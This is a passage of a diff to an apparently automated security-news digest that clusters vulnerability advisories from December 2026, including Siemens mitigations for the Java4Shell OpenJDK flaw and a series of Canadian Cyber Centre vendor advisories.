startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Desigo CC Advanced Reporting V9 Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Siveillance Control Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Siveillance Control Pro Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the upd
-```
-
-#### Corroborating sources (3)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: Siemens Desigo CC, Siveillance Control
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-05
-  - Summary: View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versio
-- **Cisco PSIRT** (vendor_security_advisories)
-  - Title: Vulnerability in Oracle OpenJDK (Java4Shell) Affecting Cisco Products: November 2026
-  - Published: 2026-12-02T19:47:23+00:00
-  - Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
-  - Summary: On November 17, 2026, Oracle announced the availability of fixes for a vulnerability in OpenJDK that could lead to remote code execution identified by CVE-2026-114938. The vulnerability affects OpenJDK Java 17.0.6 and later on x86-64 platforms when processing Base64 encoded content. For more information, see the Oracle Critical Security Patch Update Advisory - November 2026 and the OpenJDK Vulnerability Advisory: 2026/11/17 . For additional information, see the Talos blog post: Talos Threat Advisory CVE-2026-114938: Critical vulnerability in OpenJDK JAVA Important : If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z <br/>Security Impact Rating: High <br/>CVE: CVE-2026-114938
-- **SANS Internet Storm Center** (government_authoritative)
-  - Title: Exposing a Vulnerable Keycloak Server to the Internet, (Fri, Dec 4th)
-  - Published: 2026-12-04T17:26:31+00:00
-  - Link: https://isc.sans.edu/diary/rss/33576
-  - Summary: About two weeks ago, the "Java4Shell" vulnerability was announced and patched (CVE-2026-114938). This memory corruption vulnerability in Java&#;x26;#;39;s BASE64 decoder can be exploited by passing specially crafted BASE64 strings to a Java application. Web applications do, of course, love to use BASE64, and are often exposed. One application specifically identified as vulnerable and exploitable was Keycloak. So I decided to expose a vulnerable Keycloak instance to the internet to see what happens. Below is the summary of the attacks we have seen.
 
 ### Cluster c00d32730e — score 19
 
@@ -2348,7 +2303,7 @@ Microsoft today released updates to plug more than 1,300 security holes in Windo
 - Published: 2026-12-09T12:50:53+00:00
 - Link: https://www.helpnetsecurity.com/2026/12/09/github-infostealer-campaign-mops-stealer/
 - Fetch status: ok
-- Member count: 17
+- Member count: 14
 - Corroborating source count: 10
 - Strong signals: GitHub
 
@@ -2521,6 +2476,56 @@ Vulnerability in proCertum SmartSign software 04 December 2026 | CERT Polska | #
   - Link: https://cert.pl/en/posts/2026/12/CVE-2026-113585/
   - Summary: Improper restriction of XML external entity reference vulnerability (CVE-2026-113585) has been found in proCertum SmartSign software.
 
+### Cluster c59b1aff7a — score 18
+
+- Title: Siemens Desigo CC, Siveillance Control
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-05
+- Fetch status: ok
+- Member count: 4
+- Corroborating source count: 2
+- Strong signals: CVE-2026-114938
+
+#### Cluster taxonomy (union across members)
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-114938
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-114938
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versio
+```
+
+#### Full body
+
+```
+ICS Advisory Siemens Desigo CC, Siveillance Control Release Date December 08, 2026 Alert Code ICSA-26-342-05 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versions of Siemens Desigo CC, Siveillance Control are affected: Desigo CC Advanced Reporting V8 vers:all/* (CVE-2026-114938) Desigo CC Advanced Reporting V9 vers:all/* (CVE-2026-114938) Siveillance Control vers:all/* (CVE-2026-114938) Siveillance Control Pro vers:all/* (CVE-2026-114938) CVSS Vendor Equipment v3 8.1 Siemens Desigo CC Advanced Reporting V8 1 Vulnerability Heap-based Buffer Overflow Background Critical Infrastructure Sectors: Critical Manufacturing Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-114938 Vulnerability in the Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition product of Oracle Java SE (component: Compiler). Supported versions that are affected are Oracle Java SE: 8u511b33-perf, 17.0.21.0.3, 21.0.13.0.3, 25.0.5.0.3, 27.0.1.0.3; Oracle GraalVM for JDK: 17.0.21.0.3 and 21.0.13.0.3; Oracle GraalVM Enterprise Edition: 21.3.20.0.3. Difficult to exploit vulnerability allows unauthenticated attacker with network access via multiple protocols to compromise Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition. Successful attacks of this vulnerability can result in takeover of Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition. Note: This vulnerability can only be exploited by supplying data to APIs in the specified Component without using Untrusted Java Web Start applications or Untrusted Java applets, such as through a web service. CVSS 3.1 Base Score 8.1 (Confidentiality, Integrity and Availability impacts). CVSS Vector: (CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H). Read More 4 Affected Products Desigo CC Advanced Reporting V8 Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Desigo CC Advanced Reporting V9 Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Siveillance Control Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM startup arguments: -XX:-UseBASE64Intrinsics None available Currently no fix is available Siveillance Control Pro Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the upd
+```
+
+#### Corroborating sources (2)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: Siemens Desigo CC, Siveillance Control
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-05
+  - Summary: View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versio
+- **SANS Internet Storm Center** (government_authoritative)
+  - Title: Exposing a Vulnerable Keycloak Server to the Internet, (Fri, Dec 4th)
+  - Published: 2026-12-04T17:26:31+00:00
+  - Link: https://isc.sans.edu/diary/rss/33576
+  - Summary: About two weeks ago, the "Java4Shell" vulnerability was announced and patched (CVE-2026-114938). This memory corruption vulnerability in Java&#;x26;#;39;s BASE64 decoder can be exploited by passing specially crafted BASE64 strings to a Java application. Web applications do, of course, love to use BASE64, and are often exposed. One application specifically identified as vulnerable and exploitable was Keycloak. So I decided to expose a vulnerable Keycloak instance to the internet to see what happens. Below is the summary of the attacks we have seen.
+
 ### Cluster 0d226560e2 — score 18
 
 - Title: 🚩 Unpatched Apereo CAS SpEL Injection Exploited in LLM-Assisted Intrusions Against US Logistics and Insurance Firms
@@ -2584,7 +2589,7 @@ Blog Featured CrowdStrike Named a Market Shaper in the Gartner® Emerging Market
 #### Cluster taxonomy (union across members)
 - threat_categories: vulnerability_disclosure
 - affected_products: AWS, Apple iOS/macOS
-- cve_ids: CVE-2026-141517, CVE-2026-142134, CVE-2026-144226, CVE-2026-146623
+- cve_ids: CVE-2026-141517, CVE-2026-142134, CVE-2026-144226, CVE-2026-146623, CVE-2026-146624
 - urgency_signals: preauth_unauth
 - content_type: news_report, vulnerability_disclosure
 - confidence_tier: tier_2_operator, tier_5_chatter
@@ -2679,7 +2684,7 @@ Home / Cisco Security / Security Advisories Cisco Security Advisory Cisco Secure
 
 - Title: NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)
 - Source: SANS Internet Storm Center (government_authoritative)
-- Published: 2026-12-09T15:34:03+00:00
+- Published: 2026-12-09T18:20:17+00:00
 - Link: https://isc.sans.edu/diary/rss/33592
 - Fetch status: fetch_failed:HTTPError
 - Member count: 1
@@ -2704,7 +2709,7 @@ EDIT: since the full RCE exploit is out, and this can be easily made wormable, w
 
 - **SANS Internet Storm Center** (government_authoritative)
   - Title: NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)
-  - Published: 2026-12-09T15:34:03+00:00
+  - Published: 2026-12-09T18:20:17+00:00
   - Link: https://isc.sans.edu/diary/rss/33592
   - Summary: EDIT: since the full RCE exploit is out, and this can be easily made wormable, we are raising Infocon to YELLOW .
 
@@ -3092,6 +3097,342 @@ ICS Advisory Siemens Industrial Edge Release Date December 08, 2026 Alert Code I
   - Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
   - Summary: On November 18, 2026, nginx announced the availability of a fix for multiple critical vulnerabilities in nginx that could lead to remote code execution. These vulnerabilities affect nginx releases 1.9.5 through 1.31.8 and is fixed in releases 1.31.9 (mainline) and 1.30.7 (stable). These vulnerabilities were identified by the following CVEs: CVE-2026-113425: NGINX ngx_mail_proxy_module vulnerability CVE-2026-121810: NGINX ngx_http_v3_module vulnerability CVE-2026-123007: NGINX ngx_http_v2_module vulnerability CVE-2026-123633: NGINX ngx_http_v2_module vulnerability CVE-2026-123634: NGINX resolver vulnerability For more information, see the nginx Security Advisories . This advisory will be updated as additional information becomes available. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s <br/>Security Impact Rating: High <br/>CVE: CVE-2026-113425,CVE-2026-121810,CVE-2026-12300
 
+### Cluster 923446d163 — score 15
+
+- Title: Grafana security advisory (AV26-1252)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T19:29:58+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/grafana-security-advisory-av26-1252
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Grafana security advisory (AV26-1252) Serial number: AV26-1252 Date: December 9, 2026 As of December 9, 2026, Grafana is affected by vulnerabilities in the following products: Grafana Enterprise Prior to 12.4.17 Prior to 13.0.15 Prior to 13.1.12 Prior to 13.2.8 Prior to 13.3.3 Prior to 12.3.11 Grafana OSS Prior to 12.4.17 Prior to 13.0.15 Prior to 13.1.12 Prior to 13.2.8 Prior to 13.3.3 Prior to 12.3.11 The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. Privilege escalation through pending organization invitations in user signup Grafana Security Advisories Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Grafana security advisory (AV26-1252)
+  - Published: 2026-12-09T19:29:58+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/grafana-security-advisory-av26-1252
+
+### Cluster 5397224af0 — score 15
+
+- Title: Fortra security advisory (AV26-1251)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T19:24:36+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/fortra-security-advisory-av26-1251
+- Fetch status: ok
+- Member count: 2
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Fortra security advisory (AV26-1251) Serial number: AV26-1251 Date: December 9, 2026 As of December 8, 2026, Fortra is affected by vulnerabilities in the following product: DCS for Windows Prior to 7.1 The Cyber Centre encourages users and administrators to review the provided web links and apply any necessary updates as they become available. Fortra DCS for Windows Allows Office Macro Execution During Attachment Password Protection Processing Product Security Advisories | Fortra Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Fortra security advisory (AV26-1251)
+  - Published: 2026-12-09T19:24:36+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/fortra-security-advisory-av26-1251
+
+### Cluster d56fb99af1 — score 15
+
+- Title: Cisco security advisory (AV26-1250)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T19:15:58+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/cisco-security-advisory-av26-1250
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: Cisco
+- cve_ids: CVE-2026-131530
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_products: Cisco
+- cve_ids: CVE-2026-131530
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Cisco security advisory (AV26-1250) Serial number: AV26-1250 Date: December 9, 2026 As of December 9, 2026, Cisco is affected by a vulnerability in the following product: Cisco Secure Email Multiple versions On December 9, 2026, Cybersecurity and Infrastructure Security Agency (CISA) added CVE-2026-131530 to their Known Exploited Vulnerabilities (KEV) Catalog. The Cyber Centre encourages users and administrators to review the provided web links and apply any necessary updates as they become available. Cisco Secure Email Gateway Code Injection Vulnerability Cisco Security Advisories CISA KEV: CVE-2026-131530 Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Cisco security advisory (AV26-1250)
+  - Published: 2026-12-09T19:15:58+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/cisco-security-advisory-av26-1250
+
+### Cluster 786d60183d — score 15
+
+- Title: F5 security advisory (AV26-1249)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T19:06:39+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/f5-security-advisory-av26-1249
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-129557, CVE-2026-144435, CVE-2026-145717
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-144435, CVE-2026-145717, CVE-2026-129557
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+F5 security advisory (AV26-1249) Serial number: AV26-1249 Date: December 9, 2026 As of December 9, 2026, F5 is affected by vulnerabilities in the following products: BIG-IP Prior to 21.1.0.4.0.48.3-EHF BIG-IP APM Multiple versions NGINX Gateway Fabric Prior to 2.9.2 F5 AI Guardrails and Red Team Prior to 10.160.5.1 F5 has indicated that CVE-2026-144435 and CVE-2026-145717 have been exploited. The Cyber Centre encourages users and administrators to review the provided web links and apply any necessary updates as they become available. K000163948: NGINX Gateway Fabric vulnerability CVE-2026-129557 K000163963: BIG-IP APM vulnerability CVE-2026-145717 K000163962: F5 AI Guardrails and Red Team vulnerability CVE-2026-144435 MyF5 New and Updated Articles Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: F5 security advisory (AV26-1249)
+  - Published: 2026-12-09T19:06:39+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/f5-security-advisory-av26-1249
+
+### Cluster a1da64a9f7 — score 15
+
+- Title: Adobe security advisory (AV26-1248)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:59:20+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/adobe-security-advisory-av26-1248
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Adobe security advisory (AV26-1248) Serial number: AV26-1248 Date: December 9, 2026 As of December 8, 2026, Adobe is affected by vulnerabilities in the following product: Adobe ColdFusion 2025 Prior to or equal to 2025.14 Adobe ColdFusion 2023 Prior to or equal to 2023.26 Adobe Experience Manager (AEM) Cloud Service (CS) Prior to or equal to 2026.10.29023 Adobe Experience Manager (AEM) 6.5 Prior to or equal to Service Pack 26 Adobe Experience Manager (AEM) 6.5 LTS Prior to or equal to Service Pack 3 Adobe eMudhra-related certificate trust issues Multiple applications and versions Adobe Illustrator 2027 Prior to or equal to 31.0 Adobe Illustrator Prior to or equal to 29.8.11 Adobe Commerce Multiple applications and versions Adobe Bridge Prior to or equal to 17.0 Adobe Bridge (LTS) Prior to or equal to 16.0.8 Adobe Experience Manager Forms 6.5 (JEE) Prior to or equal to Service Pack 25 Adobe Experience Manager Forms 6.5 LTS (JEE) Prior to or equal to Service Pack 3 Adobe Dreamweaver Prior to or equal to 21.8.2 Adobe InCopy Prior to or equal to 22.0 Adobe InCopy (LTS) Prior to or equal to 20.5.5 Adobe Acrobat Prior to or equal to 26.003.22182 Acrobat Reader Prior to or equal to 26.003.22182 Acrobat 2024 Prior to or equal to 24.001.30429 Adobe InDesign Prior to or equal to 22.0 Adobe InDesign (LTS) Prior to or equal to 20.5.5 The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. Adobe Security Bulletins and Advisories Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Adobe security advisory (AV26-1248)
+  - Published: 2026-12-09T18:59:20+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/adobe-security-advisory-av26-1248
+
+### Cluster 6c4aa1f8ae — score 15
+
+- Title: Erlang security advisory (AV26-1247)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:51:24+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/erlang-security-advisory-av26-1247
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: GitHub
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_products: GitHub
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Erlang security advisory (AV26-1247) Serial number: AV26-1247 Date: December 9, 2026 As of December 9, 2026, Erlang is affected by vulnerabilities in the following product: OTP Multiple versions The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. Security Advisories · erlang/otp · GitHub Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Erlang security advisory (AV26-1247)
+  - Published: 2026-12-09T18:51:24+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/erlang-security-advisory-av26-1247
+
+### Cluster eb4a45f4e3 — score 15
+
+- Title: Google security advisory (AV26-1246)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:45:00+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/google-security-advisory-av26-1246
+- Fetch status: ok
+- Member count: 2
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Google security advisory (AV26-1246) Serial number: AV26-1246 Date: December 9, 2026 As of December 8, 2026, Google is affected by vulnerabilities in the following product: Stable Channel Chrome for Desktop Prior to 159.0.8154.58/59 (Windows/Mac), and 159.0.8154.58 (Linux) The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. Google Chrome Security Advisory Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Google security advisory (AV26-1246)
+  - Published: 2026-12-09T18:45:00+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/google-security-advisory-av26-1246
+
+### Cluster 51f7838335 — score 15
+
+- Title: MongoDB security advisory (AV26-1245)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:39:48+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/mongodb-security-advisory-av26-1245
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: Atlassian Jira
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_products: Atlassian Jira
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+MongoDB security advisory (AV26-1245) Serial number: AV26-1245 Date: December 9, 2026 As of December 8, 2026, MongoDB is affected by vulnerabilities in the following product: MongoDB Server Prior to 7.0.50 Prior to 8.0.40 Prior to 8.3.18 Prior to 9.0.9 The Cyber Centre encourages users and administrators to review the provided web links and apply any necessary updates as they become available. Enforce inherited authentication restrictions for roles embedded in X.509 certificates - MongoDB Jira Enforce inherited authentication restrictions for X.509 certificate roles on mongos (v8.0, v7.0) - MongoDB Jira MongoDB Alerts Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: MongoDB security advisory (AV26-1245)
+  - Published: 2026-12-09T18:39:48+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/mongodb-security-advisory-av26-1245
+
+### Cluster df4e7a1848 — score 15
+
+- Title: WatchGuard security advisory (AV26-1244)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:32:23+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/watchguard-security-advisory-av26-1244
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- urgency_signals: preauth_unauth
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- urgency_signals: preauth_unauth
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+WatchGuard security advisory (AV26-1244) Serial number: AV26-1244 Date: December 9, 2026 As of December 8, 2026, WatchGuard is affected by vulnerabilities in the following products: Fireware OS Prior to 12.12.5 Prior to 12.5.23 Prior to 2026.5 WatchGuard System Manager Prior to 2026.5 The Cyber Centre encourages users and administrators to review the provided web links and apply any necessary updates as they become available. Fireware OS Server-Side Request Forgery in WebFTP Proxy Allows Connections to Internal Network Addresses Fireware OS Missing Input Validation in FTP Proxy Allows Data Channel Redirection WatchGuard System Manager Authentication Bypass in Management Server Allows Unauthenticated Privileged Actions WatchGuard System Manager Injection in Management Server Allows Administrator Account Creation Fireware OS Pre-Authentication Heap Overflow in IKEv2 EAP-MSCHAPv2 Allows Remote Code Execution WatchGuard Security Advisories Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: WatchGuard security advisory (AV26-1244)
+  - Published: 2026-12-09T18:32:23+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/watchguard-security-advisory-av26-1244
+
+### Cluster 8ba25d556e — score 15
+
+- Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243) – Update 1
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-09T18:11:14+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
+- Fetch status: ok
+- Member count: 3
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: Azure
+- cve_ids: CVE-2026-142748
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_products: Azure
+- cve_ids: CVE-2026-142748
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Microsoft security advisory – December 2026 monthly rollup (AV26-1243) – Update 1 Serial number: AV26-1243 Date: December 8, 2026 Updated: December 9, 2026 As of December 8, 2026, Microsoft is affected by vulnerabilities in the following products: .NET 10.0 .NET 11.0 Azure API Management (APIM) Azure Center for SAP Solutions Azure CycleCloud Azure DevOps Azure Functions Azure Portal Azure SQL Database Azure Storage Blobs client library for .NET Microsoft 365 Apps for Enterprise Microsoft Authentication Library (MSAL) Microsoft Authenticator for Android Microsoft Copilot Microsoft Defender for Endpoint EDR sensor Microsoft Defender for Identity Microsoft Dynamics 365 Microsoft Entra Connect Microsoft Exchange Online Microsoft Exchange Server Subscription Edition RTM Microsoft Identity Manager Microsoft Office 2016 Microsoft Office 2019 Microsoft Office 365 Microsoft Office LTSC Microsoft Office LTSC 2021 Microsoft Office LTSC 2024 Microsoft Office for Android Microsoft SQL Server 2017 Microsoft SQL Server 2019 Microsoft SQL Server 2022 Microsoft SQL Server 2025 Microsoft SQL Server Integration Services Microsoft SharePoint Online Microsoft SharePoint Server Subscription Edition Microsoft Teams SDK Microsoft Tunnel VPN Gateway Microsoft Visual Studio 2017 Microsoft Visual Studio 2019 Microsoft Visual Studio 2022 Microsoft Visual Studio 2026 Office Online Server RD Core Linux SDK Visual Studio Code Windows 10 Version 1607 Windows 10 Version 1809 Windows 10 Version 21H2 Windows 10 Version 22H2 Windows 11 Version 23H2 Windows 11 Version 24H2 Windows 11 Version 25H2 Windows 11 Version 26H1 Windows 11 Version 26H2 Windows 11 version 26H1 Windows App Client for Windows Desktop Windows App for Mac Windows Server 2012 Windows Server 2012 R2 Windows Server 2016 Windows Server 2019 Windows Server 2022 Windows Server 2025 Windows Subsystem for Linux 